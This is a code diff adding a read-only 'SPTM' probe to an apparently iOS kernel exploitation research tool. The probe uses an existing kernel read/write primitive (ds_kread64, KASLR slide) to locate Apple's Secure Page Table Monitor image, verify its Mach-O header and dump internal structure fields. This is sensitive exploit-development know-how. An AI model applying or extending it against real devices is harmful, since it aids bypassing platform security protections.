@@ -218,6 +218,12 @@ final class AGXUATProbe {
         let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
         emit(String(format: "kernbase=0x%llx slide=0x%llx", kernbase, slide))
 
+        if step == 13 {
+            focusedSptmRead(kernbase: kernbase)
+            emit("FOCUS: done")
+            return
+        }
+
         if step == 12 {
             focusedSioDma()
             emit("FOCUS: done")
@@ -2692,6 +2698,59 @@ final class AGXUATProbe {
             }
             idx += 1
         }
+    }
+
+    /// Corrected SPTM readability probe. Every observed panic header shows
+    /// `SPTM load address == KernelCache base - 0x20000000` (kernbase is the
+    /// probe's kernbase). The old probe used hardcoded static/panic addresses
+    /// and faulted on an unmapped hole. Read-only: no writes; park after every
+    /// read.
+    private func focusedSptmRead(kernbase: UInt64) {
+        emit("SPTM: start")
+        guard laramgr.shared.dsready else { emit("SPTM: KRW not ready"); return }
+        parkKRW()
+        guard kernbase != 0 else { emit("SPTM: zero kernbase"); return }
+        let target = kernbase &- 0x2000_0000
+        emit(String(format: "SPTM: kernbase=0x%llx target=0x%llx", kernbase, target))
+        guard ds_isvalid(target), (target & 7) == 0 else {
+            emit("SPTM: target invalid/unmapped guard")
+            return
+        }
+        var q: [UInt64] = []
+        var i = 0
+        while i < 4 {
+            let a = target &+ UInt64(i) &* 8
+            emit(String(format: "SPTM: reading q%d @0x%llx", i, a))
+            let v = ds_kread64(a)
+            ds_krw_park()
+            q.append(v)
+            emit(String(format: "SPTM: q%d=0x%016llx", i, v))
+            i += 1
+        }
+        let magicOK = (q[0] & 0xffff_ffff) == 0xfeed_facf
+        emit("SPTM: mach-o magic match=\(magicOK)")
+        if !magicOK {
+            emit("SPTM: done (target mapped but not Mach-O header)")
+            return
+        }
+        let gAddr = target &+ 0x81dd0
+        emit(String(format: "SPTM: reading G* @0x%llx", gAddr))
+        let g = ds_kread64(gAddr)
+        ds_krw_park()
+        emit(String(format: "SPTM: G*=0x%016llx", g))
+        guard ds_isvalid(g), (g & 7) == 0, g >= target, g < target &+ 0x110000 else {
+            emit("SPTM: G not in SPTM image range; skip fields")
+            emit("SPTM: done")
+            return
+        }
+        for (name, off) in [("lock", UInt64(0x60)), ("desc", UInt64(0x78)), ("table", UInt64(0xb0))] {
+            let a = g &+ off
+            emit(String(format: "SPTM: reading G+0x%llx (%@) @0x%llx", off, name, a))
+            let v = ds_kread64(a)
+            ds_krw_park()
+            emit(String(format: "SPTM: G+0x%llx %@=0x%016llx", off, name, v))
+        }
+        emit("SPTM: done")
     }
 
     /// Read-only dump of AppleSmartIODMAController (sio-dma): object head,
